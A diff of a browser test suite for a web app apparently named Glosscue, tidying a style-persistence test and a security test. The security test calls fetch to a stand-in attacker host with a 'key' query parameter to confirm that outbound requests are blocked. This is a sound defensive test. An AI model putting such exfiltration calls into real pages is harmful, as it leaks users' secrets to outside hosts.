@@ -99,9 +99,11 @@ test("a pack from somebody else is shown first, as text", async () => {
 
 test("the style changes at once and is kept", async () => {
   await page.goto("https://glosscue.test/#style");
+  const chosen = () => page.waitForFunction(() => document.querySelector(".chip[aria-pressed=true]")?.textContent === "Cinema");
   await press("Cinema");
+  await chosen();
   await page.reload();
-  await page.waitForFunction(() => document.querySelector(".chip[aria-pressed=true]")?.textContent === "Cinema");
+  await chosen();
 });
 
 test("other websites can't show Glosscue inside themselves", async () => {
@@ -115,7 +117,7 @@ test("other websites can't show Glosscue inside themselves", async () => {
 test("foreign code can't send anything away", async () => {
   const blocked = await page.evaluate(() => fetch("https://evil.test/?key=1", { mode: "no-cors" }).then(() => false, () => true));
   assert.equal(blocked, true);
-  assert.ok(!world.asked.some(a => a.path.startsWith("UNKNOWN")));
+  assert.deepEqual(world.strangers(), []);
 });
 
 test("deleting everything really does", async () => {
